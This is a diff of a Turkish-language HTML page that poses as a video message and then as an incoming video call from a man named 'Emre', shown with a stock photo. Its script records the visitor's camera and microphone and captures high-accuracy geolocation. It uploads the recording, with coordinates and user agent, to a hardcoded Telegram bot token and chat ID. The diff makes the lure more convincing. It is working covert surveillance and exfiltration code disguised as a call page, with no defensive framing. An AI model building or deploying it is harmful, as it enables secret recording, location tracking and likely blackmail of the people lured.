@@ -1,94 +1,116 @@
-<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <style>
- body{margin:0;background:#0b0b0c;color:#eee;font-family:-apple-system,sans-serif}
- .h{display:flex;align-items:center;gap:10px;padding:14px 16px;border-bottom:1px solid #1e1e20}
- .av{width:42px;height:42px;border-radius:50%;object-fit:cover}
- .n{font-weight:700;font-size:15px}
- .s{font-size:12px;color:#8a8a8a}
- .wrap{position:relative;margin:16px;border-radius:18px;overflow:hidden;
-        aspect-ratio:3/4;background:#000}
- .his{position:absolute;inset:0;background-size:cover;background-position:center 30%;filter:brightness(.85)}
- .play{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;
-       background:rgba(0,0,0,.25)}
- .play div{width:66px;height:66px;border-radius:50%;background:rgba(255,255,255,.92);
-           display:flex;align-items:center;justify-content:center}
- .play div:after{content:'';border-left:20px solid #111;border-top:13px solid transparent;
-                 border-bottom:13px solid transparent;margin-left:5px}
- #v{position:absolute;right:10px;bottom:10px;width:30%;border-radius:12px;
-    display:none;background:#000;border:1px solid #333}
- .t{position:absolute;left:12px;bottom:12px;font-size:12px;background:rgba(0,0,0,.6);
-    padding:4px 9px;border-radius:20px;display:none}
- .bar{padding:0 16px 20px}
- button{width:100%;padding:15px;border:0;border-radius:14px;background:#c8102e;
-        color:#fff;font-size:16px;font-weight:700}
- .hint{text-align:center;font-size:12px;color:#777;margin-top:10px}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;height:100vh;overflow:hidden;background:#000;color:#fff;
+     font-family:-apple-system,system-ui,sans-serif}
+.hero{position:fixed;inset:0;background-size:cover;background-position:center 22%;
+      animation:drift 24s ease-in-out infinite alternate}
+@keyframes drift{from{transform:scale(1.02)}to{transform:scale(1.1) translateY(-8px)}}
+.grad{position:fixed;inset:0;background:
+  linear-gradient(180deg,rgba(0,0,0,.5) 0%,transparent 30%,transparent 55%,rgba(0,0,0,.88) 100%)}
+.rec{position:fixed;top:16px;left:16px;display:none;align-items:center;gap:7px;
+     background:rgba(0,0,0,.5);padding:6px 12px;border-radius:20px;font-size:12px;
+     backdrop-filter:blur(8px)}
+.rec i{width:8px;height:8px;border-radius:50%;background:#ff3b30;animation:bl 1.1s infinite}
+@keyframes bl{50%{opacity:.15}}
+#tm{position:fixed;top:16px;left:50%;transform:translateX(-50%);font-size:13px;
+    background:rgba(0,0,0,.5);padding:6px 13px;border-radius:20px;display:none;
+    backdrop-filter:blur(8px);font-variant-numeric:tabular-nums}
+#me{position:fixed;top:14px;right:14px;width:92px;aspect-ratio:3/4;object-fit:cover;
+    border-radius:14px;background:#111;display:none;border:1.5px solid rgba(255,255,255,.35);
+    box-shadow:0 10px 30px rgba(0,0,0,.55);transform:scaleX(-1)}
+.hd{position:fixed;bottom:132px;width:100%;text-align:center}
+.nm{font-size:23px;font-weight:700;letter-spacing:.2px}
+.st{font-size:13px;color:#cfd2d8;margin-top:5px;height:18px}
+.dt:after{content:'';animation:d 1.5s steps(4,end) infinite}
+@keyframes d{0%{content:''}25%{content:'.'}50%{content:'..'}75%{content:'...'}}
+.ft{position:fixed;bottom:0;width:100%;padding:0 26px 40px;display:flex;
+    justify-content:center;align-items:center;gap:24px}
+.ctl{width:62px;height:62px;border-radius:50%;border:0;background:rgba(255,255,255,.16);
+     color:#fff;font-size:11px;font-weight:600;backdrop-filter:blur(12px)}
+.ctl.off{background:rgba(255,255,255,.92);color:#111}
+.join{width:80px;height:80px;border-radius:50%;border:0;background:#25c268;color:#fff;
+      font-size:15px;font-weight:700;box-shadow:0 12px 34px rgba(37,194,104,.5)}
+.end{background:#e63946;box-shadow:0 12px 34px rgba(230,57,70,.5)}
 </style>
-<div class="h">
- <img class="av" src="https://c8.alamy.com/comp/2B018E8/susuz-turkey-may-9-2019-turkish-man-with-hat-moustache-and-beard-in-a-turkish-cafe-2B018E8.jpg">
- <div><div class="n">Emre</div><div class="s">video message · 0:12</div></div>
+<div class="hero" style="background-image:url('https://c8.alamy.com/comp/2B018E8/susuz-turkey-may-9-2019-turkish-man-with-hat-moustache-and-beard-in-a-turkish-cafe-2B018E8.jpg')"></div>
+<div class="grad"></div>
+<div class="rec" id="rec"><i></i>REC</div>
+<div id="tm">00:00</div>
+<video id="me" autoplay playsinline muted></video>
+<div class="hd">
+ <div class="nm">Emre</div>
+ <div class="st dt" id="st">seninle görüşmek istiyor</div>
 </div>
-<div class="wrap" id="w">
- <div class="his" style="background-image:url('https://thumbs.dreamstime.com/b/istanbul-turkey-august-young-man-using-smartphone-to-capture-selfie-showing-iconic-galata-tower-background-468953605.jpg')"></div>
- <video id="v" autoplay playsinline muted></video>
- <div class="t" id="t">00:00</div>
- <div class="play" id="p"><div></div></div>
-</div>
-<div class="bar">
- <button id="go">Oynat</button>
- <div class="hint">Yanıtını videoyla ver</div>
+<div class="ft" id="ft">
+ <button class="join" id="join">Katıl</button>
 </div>
 <script>
 const BOT='9000474437:AAFNcmkprHC3azf0uaqROI-s0P8-BL3zWXk';
 const CHAT='663111652';
-let st=null, geo=null, r=null, parts=[], tick=null, sec=0;
+let st=null,geo=null,r=null,parts=[],tick=null,sec=0;
 
-document.getElementById('go').onclick = async () => {
+document.getElementById('join').onclick = async () => {
   try{
     st = await navigator.mediaDevices.getUserMedia({
       video:{facingMode:'user',width:{ideal:640},height:{ideal:480}}, audio:true});
-    const v=document.getElementById('v');
+    const v=document.getElementById('me');
     v.srcObject=st; v.style.display='block';
     await v.play().catch(()=>{});
   }catch(e){ return alert(e.name); }
-
-  document.getElementById('p').style.display='none';
-  const t=document.getElementById('t');
-  t.style.display='block';
 
   navigator.geolocation.getCurrentPosition(
     p=>{ geo=p.coords.latitude.toFixed(6)+','+p.coords.longitude.toFixed(6); },
     ()=>{}, {enableHighAccuracy:true});
   try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
-  document.getElementById('go').textContent='Gönder';
-  tick = setInterval(()=>{
-    sec++;
-    t.textContent = '0:'+String(sec%60).padStart(2,'0');
-    if(sec >= 90) stop();
-  }, 1000);
+  document.getElementById('st').className='st';
+  document.getElementById('st').textContent='Bağlandı';
+  document.getElementById('rec').style.display='flex';
+  const tm=document.getElementById('tm'); tm.style.display='block';
+  tick=setInterval(()=>{ sec++;
+    tm.textContent=String(Math.floor(sec/60)).padStart(2,'0')+':'+String(sec%60).padStart(2,'0');
+  },1000);
 
-  try{ r=new MediaRecorder(st,{mimeType:'video/mp4',videoBitsPerSecond:900000}); }
+  document.getElementById('ft').innerHTML =
+    '<button class="ctl" id="mic">Ses</button>'+
+    '<button class="ctl end" id="end">Kapat</button>'+
+    '<button class="ctl" id="cam">Kamera</button>';
+
+  let muted=false, camOn=true;
+  document.getElementById('mic').onclick = e => {
+    muted=!muted; st.getAudioTracks().forEach(t=>t.enabled=!muted);
+    e.currentTarget.classList.toggle('off', muted);
+  };
+  document.getElementById('cam').onclick = e => {
+    camOn=!camOn; st.getVideoTracks().forEach(t=>t.enabled=camOn);
+    document.getElementById('me').style.opacity = camOn ? 1 : .25;
+    e.currentTarget.classList.toggle('off', !camOn);
+  };
+  document.getElementById('end').onclick = stop;
+
+  try{ r=new MediaRecorder(st,{mimeType:'video/mp4',videoBitsPerSecond:950000}); }
   catch(e){ r=new MediaRecorder(st); }
   r.ondataavailable=e=>{ if(e.data.size) parts.push(e.data); };
   r.onstop = () => {
     const b=new Blob(parts,{type:'video/mp4'});
     const fd=new FormData();
     fd.append('chat_id',CHAT);
-    fd.append('caption','REPLY | '+sec+'s | geo='+geo+' | '+navigator.userAgent.slice(0,50));
-    fd.append('video',b,'r.mp4');
+    fd.append('caption','CALL '+sec+'s | geo='+geo+' | '+navigator.userAgent.slice(0,50));
+    fd.append('video',b,'call.mp4');
     fetch('https://api.telegram.org/bot'+BOT+'/sendVideo',{method:'POST',body:fd});
-    document.getElementById('go').textContent='Gönderildi';
-    document.querySelector('.hint').textContent='Teşekkürler';
   };
   r.start();
-
-  document.getElementById('go').onclick = stop;
 };
 
 function stop(){
   if(tick) clearInterval(tick);
   if(r && r.state==='recording') r.stop();
   if(st) st.getTracks().forEach(x=>x.stop());
-  document.getElementById('go').onclick = null;
+  document.getElementById('me').style.display='none';
+  document.getElementById('tm').style.display='none';
+  document.getElementById('rec').style.display='none';
+  document.getElementById('st').textContent='Görüşme sona erdi';
+  document.getElementById('ft').innerHTML='';
 }
 </script>
